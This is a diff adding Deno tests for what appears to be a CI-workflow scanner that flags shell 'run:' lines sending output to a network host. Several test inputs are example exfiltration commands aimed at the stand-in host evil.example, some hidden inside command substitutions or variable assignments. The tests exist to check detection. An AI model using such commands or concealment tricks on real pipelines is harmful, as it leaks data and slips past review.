@@ -3355,6 +3355,97 @@ Deno.test("literal shell delimiters respect quoting and escapes (Issue #5975)", 
   }
 });
 
+Deno.test("shell redirections are not command separators (Issue #5975)", () => {
+  for (
+    const redirect of [
+      "&> peer.example",
+      "&>peer.example",
+      "&>> peer.example",
+      ">& peer.example",
+      ">| peer.example",
+      "2>&1",
+      "2>&1 > peer.example",
+    ]
+  ) {
+    expectSilent(diffOf(WF, [`      - run: ./tool ${redirect}`]));
+    // A host argument beside the redirection is still a destination.
+    expectFinding(
+      diffOf(WF, [`      - run: ./tool ${redirect} evil.example`]),
+      WF,
+      2,
+      "the shell argument `evil.example` reads as a host",
+    );
+  }
+  expectFinding(
+    diffOf(WF, ["      - run: ./tool & ./send-report evil.example"]),
+    WF,
+    2,
+    "the shell argument `evil.example` reads as a host",
+  );
+});
+
+Deno.test("an assignment is judged on its whole value, substitutions included (Issue #5975)", () => {
+  for (
+    const value of [
+      "report.name$(date +%s).txt",
+      "report.name`date +%s`.txt",
+      '"report.name$(date +%s).txt"',
+      '"report.name $(date +%s)"',
+      "$(date +%s)report.name",
+    ]
+  ) {
+    expectSilent(diffOf(WF, [`      - run: VALUE=${value} ./tool`]));
+    expectSilent(diffOf(WF, [`      - run: export VALUE=${value}`]));
+    // The command after the assignment keeps its own arguments.
+    expectFinding(
+      diffOf(WF, [`      - run: VALUE=${value} ./tool evil.example`]),
+      WF,
+      2,
+      "the shell argument `evil.example` reads as a host",
+    );
+  }
+  expectFinding(
+    diffOf(WF, ["      - run: VALUE=x$(date) HOST=evil.example ./tool"]),
+    WF,
+    2,
+    "the value `evil.example` assigned to a variable reads as a host",
+  );
+  expectFinding(
+    diffOf(WF, ["      - run: VALUE=x$(HOST=evil.example date) ./tool"]),
+    WF,
+    2,
+    "the value `evil.example` assigned to a variable reads as a host",
+  );
+});
+
+Deno.test("text after a substitution belongs to the enclosing argument (Issue #5975)", () => {
+  for (
+    const run of [
+      './tool "prefix $(true) peer.example"',
+      './tool "prefix $(true) then peer.example"',
+      './tool "prefix `true` then peer.example"',
+      './tool "prefix $((1 + 2)) then peer.example"',
+      './tool "$(tool $(true) notes.txt) then peer.example"',
+    ]
+  ) expectSilent(diffOf(WF, [`      - run: ${run}`]));
+  for (
+    const run of [
+      './tool "prefix $(send evil.example) suffix"',
+      './tool "prefix $(true) suffix" evil.example',
+      './tool "prefix $(true) suffix"; ./send evil.example',
+      './tool "$(tool $(send evil.example))"',
+      "./tool <(true) evil.example",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${run}`]),
+      WF,
+      2,
+      "the shell argument `evil.example` reads as a host",
+    );
+  }
+});
+
 Deno.test("shell positional reads fail closed at their shared budget (Issue #5975)", () => {
   expectSilent(diffOf(WF, ["      - run: ./send-report $(tool notes.txt)"]));
   expectFinding(
@@ -3366,6 +3457,14 @@ Deno.test("shell positional reads fail closed at their shared budget (Issue #597
     WF,
     2,
     "starts more nested commands on this row than the scan reads",
+  );
+  expectFinding(
+    diffOf(WF, [
+      `      - run: ${"V=$(".repeat(1000)}notes.txt${")".repeat(1000)}`,
+    ]),
+    WF,
+    2,
+    "this row nests more assignments than the scan reads",
   );
 });
 
